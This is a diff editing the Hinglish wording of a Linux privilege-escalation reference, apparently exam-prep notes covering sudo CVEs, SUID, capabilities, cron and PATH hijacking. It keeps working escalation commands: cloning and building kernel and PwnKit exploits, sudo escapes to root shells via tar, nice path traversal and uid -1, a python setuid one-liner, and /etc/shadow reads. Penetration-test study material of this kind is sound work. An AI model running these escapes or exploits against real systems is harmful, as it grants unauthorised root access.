@@ -2,12 +2,12 @@
 <h2 id="ref-12-privilege-escalation-linux-every-vector">12. PRIVILEGE ESCALATION --- LINUX (HAR VECTOR)</h2>
 <div class="privescUnifiedIndex">
 <!-- #847: index mirrors privesc-unified.js MAP; update together. -->
-<p><b>Privilege Escalation — Ek Hi Jagah: unified index.</b> Unified desk me Linux (12.x) aur Windows (13.x) dono me wahi 12 steps, usi order me hain. Pehle apna step chuno, phir apna OS. Neeche wale detailed sections usi vector order me hain. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) aur Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) unified desk ke har step ke andar linked hain.</p>
+<p><b>Privilege Escalation — Ek Hi Jagah: unified index.</b> Unified desk me Linux (12.x) aur Windows (13.x) dono me wahi 12 steps, usi order me hain. Pehle apna step chuno, phir apna OS. Neeche wale detailed sections usi vector order me hain. Windows-only checks (Potato/token, DPAPI, named pipes, LAPS, DLL hijack, SeBackup) aur Linux-only checks (sudo, SUID/caps, cron/systemd, containers, NFS) unified desk ke har step ke andar link kiye gaye hain.</p>
 <table>
 <tr><th>Step</th><th>Linux (12.x)</th><th>Windows (13.x)</th></tr>
-<tr><td>1. Baseline (shuruaati jaankari)</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">12.11 Situational awareness — yahan se shuru karo →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Windows post-shell workflow →</button></td></tr>
+<tr><td>1. Baseline (shuru ki jaankari)</td><td><button type="button" onclick="openRef('ref-12-11-linux-privesc-situational-awareness-always-start-here')">12.11 Situational awareness — yahan se shuru karo →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Windows post-shell workflow →</button></td></tr>
 <tr><td>2. Filesystem / software triage</td><td><button type="button" onclick="openRef('ref-12-31-linux-practical-attack-trees-finding-validation-path')">12.31 Linux attack trees →</button></td><td><button type="button" onclick="openRef('ref-13-0-filesystem-triage')">13.1 Fast filesystem triage →</button></td></tr>
-<tr><td>3. Automated pass — SAVE KARO + PADHO</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">12.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">13.2 Automated tools — ye pehle chalao →</button></td></tr>
+<tr><td>3. Automated pass — SAVE KARO AUR PADHO</td><td><button type="button" onclick="openRef('ref-12-12-automated-enumeration-run-then-manually-validate')">12.12 Automated enumeration →</button></td><td><button type="button" onclick="openRef('ref-13-1-automated-tools-run-these-first')">13.2 Automated tools — ye pehle chalao →</button></td></tr>
 <tr><td>4. Credentials / secrets</td><td><button type="button" onclick="openRef('ref-12-21-ssh-credentials-secrets')">12.21 SSH, credentials &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-6-dpapi-credential-stores')">13.8 DPAPI / credential stores →</button></td></tr>
 <tr><td>5. Privilege mechanism</td><td><button type="button" onclick="openRef('ref-12-13-sudo-configuration-escapes-cves')">12.13 Sudo — configuration, escapes &amp; CVEs →</button></td><td><button type="button" onclick="openRef('ref-13-4-token-impersonation-potato-decision-tree')">13.6 Token / Potato decision tree →</button></td></tr>
 <tr><td>6. SUID / services &amp; permissions</td><td><button type="button" onclick="openRef('ref-12-14-suid-sgid-binaries')">12.14 SUID / SGID binaries →</button></td><td><button type="button" onclick="openRef('ref-13-2-services-acl-binary-registry-path')">13.3 Services — ACL + binary + registry + path →</button></td></tr>
@@ -15,8 +15,8 @@
 <tr><td>8. Processes / listeners</td><td><button type="button" onclick="openRef('ref-12-22-processes-proc-ipc-secrets-in-memory')">12.22 Processes, /proc, IPC &amp; secrets →</button></td><td><button type="button" onclick="openRef('ref-13-5-named-pipes-ipc')">13.13 Named pipes / IPC →</button></td></tr>
 <tr><td>9. Writable / registry &amp; config</td><td><button type="button" onclick="openRef('ref-12-15-writable-files-directories-ownership')">12.15 Writable files &amp; ownership →</button></td><td><button type="button" onclick="openRef('ref-13-10-registry-acl-file-permission-methodology')">13.11 Registry / ACL / file permissions →</button></td></tr>
 <tr><td>10. Installed / custom apps &amp; groups</td><td><button type="button" onclick="openRef('ref-12-20-nfs-rpc-network-filesystems')">12.20 NFS →</button> <button type="button" onclick="openRef('ref-12-25-containers-docker-lxc-lxd')">12.25 Containers →</button> <button type="button" onclick="openRef('ref-12-24-snap-apparmor-security-frameworks')">12.24 Snap →</button> <button type="button" onclick="openRef('ref-12-27-application-language-plugin-hijacking')">12.27 App hijack →</button></td><td><button type="button" onclick="openRef('ref-13-0-v16-windows-post-shell-workflow')">13.1 Installed / custom applications →</button></td></tr>
-<tr><td>11. Context badle to dobara enumeration</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">13.15 Windows privesc decision tree →</button></td></tr>
-<tr><td>12. Kernel / driver / CVE SABSE AAKHIR ME</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">12.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">13.14 Kernel / driver CVE triage →</button></td></tr>
+<tr><td>11. Context badle to dobara enumeration karo</td><td><button type="button" onclick="openRef('ref-10-2-linux-internal-enumeration-advanced')">10.2 Linux internal enumeration — advanced →</button></td><td><button type="button" onclick="openRef('ref-13-14-windows-privesc-decision-tree')">13.15 Windows privesc decision tree →</button></td></tr>
+<tr><td>12. Kernel / driver / CVE SABSE AAKHIR MEIN</td><td><button type="button" onclick="openRef('ref-12-28-kernel-driver-package-cve-triage')">12.28 Kernel / driver / package CVE triage →</button></td><td><button type="button" onclick="openRef('ref-13-12-kernel-driver-cve-triage')">13.14 Kernel / driver CVE triage →</button></td></tr>
 </table>
 </div>
 <details id="ref-12-1-copy-fail-cve-2026-31431">
@@ -26,8 +26,8 @@
 <li>Alternate Python PoC:
 <a data-pre-exam-only href="https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py" target="_blank" rel="noopener noreferrer">https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py ↗</a></li>
 </ul>
-<p>Linux kernel local privilege escalation research/PoCs. Exact kernel/distro build aur prerequisites verify karo.</p>
-<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Affected (PoC repos ke hisab se): 4.14 se kernels; fixed in 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — use se pehle target distro ke liye exact fixed kernel NVD se confirm karo. Pehle check karo: <code>uname -r; lsmod | grep algif_aead</code> (ye <code>AF_ALG</code>/<code>algif_aead</code> path ek prerequisite hai). <code>danielino</code> fork Theori PoC ke muqable unverified hai — use unverified hi maano.</p>
+<p>Ye Linux kernel local privilege escalation ki research/PoCs hain. Exact kernel/distro build aur prerequisites pehle verify karo.</p>
+<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Affected hain (PoC repos ke hisaab se): 4.14 se aage ke kernels; fixed hain 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — use karne se pehle target distro ke liye exact fixed kernel NVD se confirm karo. Pehle check karo: <code>uname -r; lsmod | grep algif_aead</code> (ye <code>AF_ALG</code>/<code>algif_aead</code> path ek prerequisite hai, ye pehle confirm karo). <code>danielino</code> fork Theori PoC ke muqable unverified hai — use unverified hi samjho.</p>
 <pre class="ref-code"><code class="language-bash"># Is file me koi verified runnable invocation record nahi hai — sirf version
 # match par yahan se shuru mat karo. Agar upar wala gate pass ho, to Theori repo se kaam karo:
 git clone https://github.com/theori-io/copy-fail-CVE-2026-31431
@@ -53,15 +53,15 @@ make 2&gt;/dev/null || gcc -o PwnKit PwnKit.c 2&gt;/dev/null || ls -la
 # Pehle repo README padho — is build ke liye jo entry point woh naam deta hai wahi use karo.
 # Expected success signal: PoC tumhe root shell me gira deta hai (id uid=0(root) dikhata hai).
 # Agar build fail ho ya README alag entry point naam de, to README follow karo.</code></pre>
-<p>Vulnerability maan lene se pehle distro patch/backport status verify karo. Sirf version match hona exploitability nahi hai — agar repo ka koi PoC invocation is build se match na kare, to card ko "sirf triage" mark karke aage badho.</p>
+<p>Vulnerable maan lene se pehle distro ka patch/backport status verify karo. Sirf version match ho jana matlab exploit chalega, aisa nahi hai — agar repo ka koi PoC is build par match na kare, to is card ko "sirf triage" mark karke aage badho.</p>
 </details>
 
 <details id="ref-12-2a-v16-high-yield-linux-lpe-pack">
 <summary>🔥 12.2A High-Yield Linux LPE Pack — 2023–2025, Exotic Kernel Research Se Pehle</summary>
-<p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL (sharton ke saath)</span> Ye recognition/triage cards hain. Exact distro package revisions aur prerequisites upstream banners se upar hain.</p>
+<p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL (sharton ke saath)</span> Ye pehchanne/triage ke cards hain. Upstream banner se zyada matter exact distro package revision aur prerequisites karte hain.</p>
 
 <h3>CVE-2025-32463 — sudo <code>--chroot</code> LPE</h3>
-<div class="v16Cve high"><b>ACCESS: LOCAL · PRIV: LOW · RESULT: ROOT EoP</b><br>30 Jun 2025 ko disclose hua · CVSS 9.3. Affected upstream sudo 1.9.14 se 1.9.17 tak; 1.9.17p1 me fixed. Is issue se sudo, sudoers evaluation ke dauraan user-selected chroot ke zariye attacker-controlled NSS configuration/library data load kar sakta hai.</div>
+<div class="v16Cve high"><b>ACCESS: LOCAL · PRIV: LOW · RESULT: ROOT EoP</b><br>30 Jun 2025 ko disclose hua · CVSS 9.3. Affected upstream sudo 1.9.14 se 1.9.17 tak; 1.9.17p1 me fixed. Is issue ki wajah se sudo, sudoers check karte waqt user ke chune hue chroot se attacker ke control wala NSS configuration/library data load kar sakta hai.</div>
 <pre class="ref-code"><code class="language-bash">sudo --version
 dpkg-query -W -f='${Package} ${Version}\n' sudo 2&gt;/dev/null
 rpm -q --qf '%{NAME}-%{VERSION}-%{RELEASE}.%{ARCH}\n' sudo 2&gt;/dev/null
@@ -76,14 +76,14 @@ sudo --chroot /tmp/chroot-test /bin/id 2&gt;&amp;1 | head -n 5
 <p>Primary: <a data-pre-exam-only href="https://www.openwall.com/lists/oss-security/2025/06/30/3" target="_blank" rel="noopener noreferrer">https://www.openwall.com/lists/oss-security/2025/06/30/3 ↗</a></p>
 
 <h3>CVE-2025-32462 — sudo <code>--host</code> rule bypass</h3>
-<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: sudoers me listed user · RESULT: potential EoP</b><br>30 Jun 2025 ko disclose hua · CVSS 2.8. Affected upstream 1.8.8 se 1.9.17 tak; 1.9.17p1 me fixed. Sirf tab relevant hai jab host-specific sudoers rules kisi doosre host ko zyada permissive banayen. <code>ALL</code>-host rules woh special condition nahi banate.</div>
+<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: sudoers me listed user · RESULT: potential EoP</b><br>30 Jun 2025 ko disclose hua · CVSS 2.8. Affected upstream 1.8.8 se 1.9.17 tak; 1.9.17p1 me fixed. Ye sirf tab kaam ka hai jab host-specific sudoers rules kisi doosre host ko zyada permissive bana dein. <code>ALL</code>-host rules se wo khaas condition nahi banti.</div>
 <pre class="ref-code"><code class="language-bash">sudo -l
 sudo -l | grep -i host  # hostname us sudoers line se lo jo is host ke alawa koi host list karti hai
 sudo -l --host=&lt;OTHER_HOSTNAME&gt;  # validation sirf tab jab host-specific sudoers clue exist kare; -h help hai, host NAHI</code></pre>
 <p>Primary: <a data-pre-exam-only href="https://www.openwall.com/lists/oss-security/2025/06/30/2" target="_blank" rel="noopener noreferrer">https://www.openwall.com/lists/oss-security/2025/06/30/2 ↗</a></p>
 
 <h3>needrestart family — CVE-2024-48990 / 48991 / 48992 / 10224 / 11003</h3>
-<div class="v16Cve high"><b>ACCESS: LOCAL · PRIV: unprivileged user · RESULT: ROOT EoP</b><br>Qualys ne paanch needrestart LPE issues report kiye (19 Nov 2024 ko disclose; paanchon CVSS 7.8; 3.8 me fixed; 0.8, Apr 2014 se present; Ubuntu Server ≥21.04 par default; Qualys ne koi PoC publish nahi kiya) jo 3.8 se pehle ke versions ko affect karte hain. 48990 PYTHONPATH · 48991 interpreter race · 48992 RUBYLIB · 10224 ScanDeps "cmd|" filename · 11003 ScanDeps eval(). Distro package revision check karo aur ye bhi ki needrestart/interpreter scanning asal me present hai ya nahi.</div>
+<div class="v16Cve high"><b>ACCESS: LOCAL · PRIV: unprivileged user · RESULT: ROOT EoP</b><br>Qualys ne paanch needrestart LPE issues report kiye (19 Nov 2024 ko disclose; paanchon CVSS 7.8; 3.8 me fixed; 0.8, Apr 2014 se present; Ubuntu Server ≥21.04 par default; Qualys ne koi PoC publish nahi kiya) jo 3.8 se pehle wale versions ko affect karte hain. 48990 PYTHONPATH · 48991 interpreter race · 48992 RUBYLIB · 10224 ScanDeps "cmd|" filename · 11003 ScanDeps eval(). Distro package revision check karo aur ye bhi dekho ki needrestart/interpreter scanning asal me present hai ya nahi.</div>
 <pre class="ref-code"><code class="language-bash">command -v needrestart
 needrestart -v 2&gt;&amp;1 | head
 dpkg-query -W -f='${Package} ${Version}\n' needrestart 2&gt;/dev/null
@@ -98,7 +98,7 @@ ps auxww | grep -i needrestart | grep -v grep
 <p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2024/11/19/qualys-tru-uncovers-five-local-privilege-escalation-vulnerabilities-in-needrestart" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2024/11/19/qualys-tru-uncovers-five-local-privilege-escalation-vulnerabilities-in-needrestart ↗</a></p>
 
 <h3>CVE-2023-4911 — Looney Tunables / glibc <code>ld.so</code></h3>
-<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: LOW · RESULT: ROOT EoP · COMPONENT: glibc dynamic loader</b><br>3 Oct 2023 ko disclose hua · CVSS 7.8 · glibc 2.34–2.38 affected, upstream 2.39 me fixed. Qualys ne default Fedora, Ubuntu aur Debian installations par local root demonstrate kiya. Alpine jaise musl-based systems us glibc path se bahar hain. Package backports matter karte hain — sirf upstream number nahi, libc6 package revision check karo. Ubuntu 22.04 ka fixed libc6 hai 2.35-0ubuntu3.8 (USN-6244-1); apne release ka USN check karo.</div>
+<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: LOW · RESULT: ROOT EoP · COMPONENT: glibc dynamic loader</b><br>3 Oct 2023 ko disclose hua · CVSS 7.8 · glibc 2.34–2.38 affected, upstream 2.39 me fixed. Qualys ne default Fedora, Ubuntu aur Debian installations par local root karke dikhaya. Alpine jaise musl-based systems is glibc wale raaste me aate hi nahi. Package backports matter karte hain — sirf upstream number mat dekho, libc6 package revision check karo. Ubuntu 22.04 ke liye fixed libc6 2.35-0ubuntu3.8 hai (USN-6244-1); apne release ka USN check karo.</div>
 <pre class="ref-code"><code class="language-bash">ldd --version 2&gt;&amp;1 | head
 dpkg-query -W -f='${Package} ${Version}\n' libc6 2&gt;/dev/null
 rpm -q --qf '%{NAME}-%{VERSION}-%{RELEASE}.%{ARCH}\n' glibc 2&gt;/dev/null
@@ -113,7 +113,7 @@ env | grep -i -E 'GLIBC_TUNABLES|LD_' ; echo "GLIBC_TUNABLES=${GLIBC_TUNABLES:-<
 <p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so ↗</a></p>
 
 <h3>CVE-2025-6018 + CVE-2025-6019 — PAM <code>allow_active</code> → libblockdev/udisks root chain</h3>
-<div class="v16Cve high"><b>ACCESS: LOCAL · RESULT: chained ROOT EoP</b><br>CVE-2025-6018 ek SUSE/openSUSE PAM path hai <code>allow_active</code>tak; CVE-2025-6019 ek libblockdev/udisks LPE hai jise <code>allow_active</code> context chahiye. 17 Jun 2025 ko disclose hua · upstream libblockdev 3.3.1 me fixed (distro packages alag-alag hain). Qualys ne doosra flaw Ubuntu, Debian, Fedora aur openSUSE par demonstrate kiya, par chain ke prerequisites distro ke hisab se alag hain: 6018 sirf SUSE PAM config hai; 6019 akela wahan kaam karta hai jahan udisks2 chalta hai.</div>
+<div class="v16Cve high"><b>ACCESS: LOCAL · RESULT: chained ROOT EoP</b><br>CVE-2025-6018 SUSE/openSUSE me PAM se <code>allow_active</code>tak ka raasta hai; CVE-2025-6019 libblockdev/udisks LPE hai jiske liye <code>allow_active</code> context chahiye. Ye 17 Jun 2025 ko disclose hua tha · upstream libblockdev 3.3.1 me fixed (distro packages alag-alag hain). Qualys ne dusra flaw Ubuntu, Debian, Fedora aur openSUSE par karke dikhaya, par chain ke prerequisites distro ke hisaab se alag hain: 6018 sirf SUSE PAM config me hai; 6019 akela wahan kaam karta hai jahan udisks2 chalta hai.</div>
 <pre class="ref-code"><code class="language-bash">cat /etc/os-release
 echo "XDG_SESSION_ID=${XDG_SESSION_ID:-<unset — expected in a non-interactive reverse shell>}"
 loginctl list-sessions 2&gt;/dev/null
@@ -262,7 +262,7 @@ sha256sum /tmp/unix-privesc-check
 chmod +x /tmp/unix-privesc-check
 /tmp/unix-privesc-check standard
 </code></pre>
-<p><strong>Rule:</strong> ek red LinPEAS finding ek lead hai, proof nahi. Asli file owner, ACL, process, version, configuration aur execution context verify karo. Linux desk wahi <code>$LHOST</code> definition aur wahi <code>-l 2</code> LSE level use karta hai jo is section me hai.</p>
+<p><strong>Rule:</strong> ek red LinPEAS finding ek lead hai, proof nahi. Asli file owner, ACL, process, version, configuration aur execution context verify karo. Linux desk wahi <code>$LHOST</code> definition aur wahi wala <code>-l 2</code> LSE level use hota hai jo is section me hai.</p>
 </details>
 <details id="ref-12-13-sudo-configuration-escapes-cves">
 <summary>🔐 12.13 Sudo --- Configuration, Escapes &amp; CVEs</summary>
@@ -291,7 +291,7 @@ ls -la /etc/sudoers.d 2&gt;/dev/null
 <li>[ ] Allowed commands se chalne wale writable scripts/configs</li>
 </ul>
 <h3>Wildcard aur argument-boundary review</h3>
-<p> <code>sudo -l</code> me wildcard dekh kar ruk mat jao. Poori command specification padho aur pata karo ki wildcard executable path me hai ya argument list me. Command arguments me sudoers wildcards path separators aur unexpected path components ko bhi match kar sakte hain; isliye jo directory prefix dekhne me narrow lage, woh asal me soch se kamzor ho sakta hai.</p>
+<p> <code>sudo -l</code> me wildcard dekh kar wahi mat ruk jao. Poori command specification padho aur pata karo ki wildcard executable path me hai ya argument list me. Command arguments me sudoers wildcard path separators aur unexpected path components ko bhi match kar sakta hai; isliye jo directory prefix dekhne me narrow lage, wo asal me soch se kamzor ho sakta hai.</p>
 <pre class="ref-code"><code class="language-bash">sudo -l
 # Assess karne ke liye example rule (illustrative hai; exact target rule confirm karo):
 # (root) /bin/nice /notes/*
@@ -306,17 +306,17 @@ sudo /bin/nice /notes/../bin/id
 # Sirf tab jab probe prove kare traversal kaam karta hai, usi path se escalate karo:
 sudo /bin/nice /notes/../bin/bash
 </code></pre>
-<p><strong>Decision checklist:</strong></p>
+<p><strong>Faisla lene ki checklist:</strong></p>
 <ul>
-<li>[ ] Kya rule executable aur har argument ko bandhta hai?</li>
-<li>[ ] Kya wildcard wahan use hua hai jahan explicit argument/path allowlist chahiye thi?</li>
+<li>[ ] Kya rule executable aur har argument ko fix kar deta hai?</li>
+<li>[ ] Kya wildcard wahan use hua hai jahan saaf argument/path allowlist honi chahiye thi?</li>
 <li>[ ] Kya allowed program doosra binary launch kar sakta hai, script padh sakta hai, plugin load kar sakta hai ya user-controlled input interpret kar sakta hai?</li>
-<li>[ ] Kya path normalization, relative paths, symlinks ya <code>..</code> intended directory se bahar nikal sakta hai?</li>
-<li>[ ] Kya exact command sudoers rule se match karta hai, aur milne wala shell asal me expected identity se chalta hai?</li>
+<li>[ ] Kya path normalization, relative paths, symlinks ya phir <code>..</code> tumhe intended directory se bahar nikaal sakte hain?</li>
+<li>[ ] Kya exact command sudoers rule se match karti hai, aur jo shell milega wo asal me expected identity se chalega?</li>
 </ul>
-<p>Testing se pehle rule aur program behavior se kamzori pehchanna prefer karo. Ye mat maano ki har wildcard rule exploitable hai; exact sudoers matching semantics aur command ki argument handling verify karo.</p>
+<p>Test karne se pehle rule aur program ke behavior se hi kamzori pehchanne ki koshish karo. Ye mat maan lo ki har wildcard rule exploitable hoga; sudoers matching asal me kaise kaam karti hai aur command arguments ko kaise handle karti hai, ye verify karo.</p>
 <p>GTFOBins: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></p>
-<p>Aam sudo escape checks, jab exact sudo rule unki ijazat de. <b>Guard: escape SIRF tab use karo jab <code>sudo -l</code> me bilkul wahi binary dikhe, un arguments ke saath jo uski ijazat dein</b> — jaise <code>find</code> sirf tab jab rule me <code>/usr/bin/find</code> (ya <code>find</code> bina kisi argument restriction ke), <code>vim</code> sirf tab jab rule me <code>vim</code>, <code>tar</code> sirf tab jab rule me <code>tar</code>. Jo binary <code>sudo -l</code> me nahi hai, use is tareeke se escape nahi kar sakte.</p>
+<p>Aam sudo escape checks, jab exact sudo rule unki ijazat de. <b>Guard: escape SIRF tab use karo jab <code>sudo -l</code> me bilkul wahi binary dikhe, un arguments ke saath jo uski ijazat dein</b> — jaise <code>find</code> sirf tab jab rule me <code>/usr/bin/find</code> (ya <code>find</code> bina kisi argument restriction ke), <code>vim</code> sirf tab jab rule me <code>vim</code>, <code>tar</code> sirf tab jab rule me <code>tar</code>. Jo binary <code>sudo -l</code> me nahi dikh raha, use is tareeke se escape nahi kar sakte.</p>
 <pre class="ref-code"><code class="language-bash"># Guard (neeche wali HAR line par lagu): escape sirf tab use karo jab `sudo -l`
 # exactly wahi binary dikhaye, aise arguments ke saath jo use permit karein. Ek baar me EK line copy karo.
 # Sirf tab jab sudo -l /usr/bin/find dikhaye (ya find, bina argument restriction):
@@ -338,12 +338,12 @@ sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/ba
 </code></pre>
 <h3>Sudo CVE references</h3>
 <ul>
-<li><strong>CVE-2021-3156 --- Baron Samedit:</strong> exact sudo version/package patch level verify karo.</li>
-<li><strong>CVE-2019-14287:</strong> 1.8.28 se pehle ka sudo. Sirf tab relevant hai jab sudoers runas specification root ko exclude kare, jaise <code>ALL=(ALL,!root)</code> — tab
-<code>sudo -u #-1 id</code> (ya <code>sudo -u #4294967295 id</code>) root ki tarah chalta hai (uid -1 wrap hokar 0 ho jata hai). Check karo: <code>sudo -l</code> me runas list dikhni chahiye jisme
-<code>!root</code>ho; agar sirf plain <code>(ALL)</code> ya <code>(root)</code>dikhaye, to ye CVE apply nahi hota. Pehle harmless test: <code>sudo -u #-1 id</code>.</li>
+<li><strong>CVE-2021-3156 --- Baron Samedit:</strong> sudo ka exact version/package patch level verify karo.</li>
+<li><strong>CVE-2019-14287:</strong> 1.8.28 se pehle ka sudo. Ye sirf tab kaam ka hai jab sudoers ki runas specification root ko exclude kare, jaise <code>ALL=(ALL,!root)</code> — tab
+<code>sudo -u #-1 id</code> (ya <code>sudo -u #4294967295 id</code>) root ki tarah chalta hai (uid -1 wrap hokar 0 ho jata hai). Check karo: <code>sudo -l</code> me runas list dikhni chahiye jismein
+<code>!root</code>ho; agar sirf plain wala <code>(ALL)</code> ya <code>(root)</code>dikhe, to ye CVE apply nahi hoga. Pehle ek harmless test karo: <code>sudo -u #-1 id</code>.</li>
 </ul>
-<p>Sirf upstream version strings par mat jao; distro backports matter karte hain.</p>
+<p>Sirf upstream version dekh kar mat jao; distro backports bhi matter karte hain.</p>
 </details>
 <details id="ref-12-14-suid-sgid-binaries">
 <summary>! 12.14 SUID / SGID Binaries</summary>
@@ -362,7 +362,7 @@ awk '$3 ~ /^.{6}[sS]/' /tmp/suid-sgid.txt   # sirf SGID, ek scan se nikala (setg
 find /usr/bin /bin /usr/sbin /sbin -perm /6000 -type f -ls 2&gt;/dev/null
 find /opt /usr/local /home /srv /var/www -perm /6000 -type f -ls 2&gt;/dev/null   # pehle custom
 </code></pre>
-<p>Har unusual/custom binary ke liye:</p>
+<p>Har unusual/custom binary ke liye ye poochho:</p>
 <pre class="ref-code"><code class="language-bash">ls -la /path/to/binary
 file /path/to/binary
 strings /path/to/binary
@@ -402,7 +402,7 @@ test -w /etc/shadow &amp;&amp; echo WRITABLE-shadow || echo "not writable: /etc/
 test -w /etc/sudoers &amp;&amp; echo WRITABLE-sudoers || echo "not writable: /etc/sudoers"
 namei -l /etc/passwd   # poori path permission chain, usi sawaal ke liye
 </code></pre>
-<p>Prioritize karo:</p>
+<p>Pehle ye dekho:</p>
 <pre class="ref-code"><code class="language-text">/etc/passwd
 /etc/shadow
 /etc/sudoers
@@ -417,7 +417,7 @@ root-owned scripts
 root-owned configuration
 service EnvironmentFile
 </code></pre>
-<h3>File ownership decision tree</h3>
+<h3>File ownership ka decision tree</h3>
 <pre class="ref-code"><code class="language-text">ROOT FILE EXECUTE KARTA HAI
        |
        +-- Kya main file modify kar sakta hun?
@@ -449,13 +449,13 @@ crontab -l 2&gt;/dev/null
 ls -la /var/spool/cron/crontabs/ 2&gt;/dev/null
 ls -la /var/spool/cron/ 2&gt;/dev/null
 </code></pre>
-<p>pspy use karo — kuch chhoone se pehle trigger cadence dekho:</p>
+<p>pspy use karo — kuch chhoone se pehle dekho ki trigger kitni der me chalta hai:</p>
 <pre class="ref-code"><code class="language-bash"># Absolute path — 12.12 ne use /tmp/pspy ke roop me download kiya (./pspy64 nahi), aur
 # yahan cwd /tmp na ho sakta hai. Pehle check karo woh exist karta hai:
 ls -l /tmp/pspy* 2&gt;/dev/null || echo "pspy not downloaded — do 12.12 first"
 /tmp/pspy -pf -i 1000
 </code></pre>
-<p>Systemd unit ke liye uska trigger usi jagah check karo — check ko sections me mat baanto:</p>
+<p>Systemd unit ka trigger wahi check karo — check ko alag-alag sections me mat baanto:</p>
 <pre class="ref-code"><code class="language-bash"># Pehle timers list karo, phir unit name usi output se chuno:
 systemctl list-timers --all
 systemctl show &lt;unit-from-list-timers&gt; -p User,ExecStart  # unit name upar wale list-timers se aata hai — cron.service kabhi hard-code mat karo (RHEL crond.service use karta hai; kuch hosts par koi cron unit nahi hoti)
@@ -478,7 +478,7 @@ systemctl show &lt;unit-from-list-timers&gt; -p User,ExecStart
 <details id="ref-12-17-path-hijacking">
 <summary>🛤️ 12.17 PATH Hijacking</summary>
 <p><code>[LINUX:PATH]</code></p>
-<p>Relative execution dhoondho:</p>
+<p>Relative execution kahan hai, ye dhoondho:</p>
 <pre class="ref-code"><code class="language-bash"># `grep -v '/'` slash wali har string hata deta hai — un absolute
 # paths samet jo PROVE karte ki binary relative nahi hai — aur har bare word rakh leta hai.
 # Plausible executable names tak filter karo, phir har ek ko $PATH ke against resolve karo:
@@ -489,14 +489,14 @@ type &lt;candidate&gt;
 # privileges drop kar deta hai — pehle strings use karo; sirf non-setuid wrapper
 # trace karo jahan permitted ho.
 </code></pre>
-<p>Phir pata karo:</p>
+<p>Phir ye pata karo:</p>
 <pre class="ref-code"><code class="language-text">Kaunsi executable resolve hoti hai?
 Use kaun execute karta hai?
 Kaunsa PATH use hota hai?
 Kya pehle wali PATH directory me likha ja sakta hai?
 Kya privileged process trigger ho sakta hai?
 </code></pre>
-<p>PATH andha-dhundh mat badlo; pehle exact execution context pakka karo.</p>
+<p>PATH andha-dhundh mat badlo; pehle pakka karo ki execution asal me kahan se hota hai.</p>
 </details>
 <details id="ref-12-18-linux-capabilities">
 <summary>⚡ 12.18 Linux Capabilities</summary>
@@ -512,19 +512,19 @@ cat /proc/self/status | grep Cap
 # Full scan sirf baad me, background me:
 #   getcap -r / 2&gt;/dev/null &gt; /tmp/getcap-all.txt 2&gt;&amp;1 &amp;
 </code></pre>
-<p>Prioritize karo — cap → binary usse kya kar sakta hai → minimal validation:</p>
+<p>Pehle ye order rakho — cap dekho, phir binary usse kya kar sakta hai, phir chhota sa validation karo:</p>
 <table>
-<thead><tr><th>Capability</th><th>IS binary ke liye iska kya matlab ho sakta hai</th><th>Minimal validation</th></tr></thead>
+<thead><tr><th>Capability</th><th>Is binary ke liye iska matlab kya hai</th><th>Minimal validation</th></tr></thead>
 <tbody>
-<tr><td><code>cap_setuid</code></td><td>Binary UID badal sakta hai</td><td>Interpreter (jaise python3): <code>python3 -c 'import os; os.setuid(0); os.system("id")'</code>. Jis binary me shell/help feature ho: woh feature use karo aur uske andar <code>id</code> check karo. Warna: koi validation available nahi — park kar do.</td></tr>
-<tr><td><code>cap_dac_read_search</code></td><td>Binary protected files/directories padh sakta hai</td><td>Binary ke read/open feature ko ek protected file par lagao jo woh khol sake (jaise <code>/etc/shadow</code> uske file argument se) aur dekho ki content wapas aata hai ya nahi.</td></tr>
+<tr><td><code>cap_setuid</code></td><td>Binary UID badal sakta hai, ye check karo</td><td>Interpreter (jaise python3): <code>python3 -c 'import os; os.setuid(0); os.system("id")'</code>. Jis binary me shell/help feature ho, wo feature use karo aur uske andar <code>id</code> check karo. Warna koi validation ka tareeka nahi hai — park kar do.</td></tr>
+<tr><td><code>cap_dac_read_search</code></td><td>Binary protected files/directories padh sakta hai</td><td>Binary ke read/open feature se ek protected file khol kar dekho jo wo khol sakta hai (jaise <code>/etc/shadow</code> uske file argument se), aur dekho ki content wapas aata hai ya nahi.</td></tr>
